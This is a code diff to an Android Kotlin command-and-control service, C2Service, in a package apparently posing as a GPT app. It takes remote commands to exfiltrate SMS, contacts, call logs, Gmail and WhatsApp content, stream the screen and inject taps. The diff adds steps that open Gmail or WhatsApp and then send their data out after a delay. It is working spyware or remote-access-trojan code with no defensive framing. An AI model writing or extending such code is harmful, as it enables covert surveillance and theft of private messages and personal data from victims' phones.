@@ -3,7 +3,9 @@ package com.fixo.gpt
 import android.app.*
 import android.content.Intent
 import android.os.Build
+import android.os.Handler
 import android.os.IBinder
+import android.os.Looper
 import android.util.Log
 import org.json.JSONObject
 
@@ -58,8 +60,20 @@ class C2Service : Service() {
                 "sms"        -> { lastStatus = "sending sms..."; Exfil.sendSms(this, net) }
                 "contacts"   -> { lastStatus = "sending contacts..."; Exfil.sendContacts(this, net) }
                 "calllog"    -> { lastStatus = "sending calllog..."; Exfil.sendCallLog(this, net) }
-                "gmail"      -> { lastStatus = "sending gmail..."; Exfil.sendGmail(net) }
-                "whatsapp"   -> { lastStatus = "sending whatsapp..."; Exfil.sendWhatsApp(net) }
+                "gmail"      -> {
+                    lastStatus = "opening Gmail..."
+                    AccessService.launchApp("com.google.android.gm")
+                    Handler(Looper.getMainLooper()).postDelayed({
+                        Exfil.sendGmail(net)
+                    }, 2500)
+                }
+                "whatsapp"   -> {
+                    lastStatus = "opening WhatsApp..."
+                    AccessService.launchApp("com.whatsapp")
+                    Handler(Looper.getMainLooper()).postDelayed({
+                        Exfil.sendWhatsApp(net)
+                    }, 2500)
+                }
                 "screen_start" -> { lastStatus = "screen starting..."; ScreenStreamer.start(this) }
                 "screen_stop"  -> { lastStatus = "screen stopping..."; ScreenStreamer.stop() }
                 "tap"        -> AccessService.tap(cmd.optInt("x"), cmd.optInt("y"))
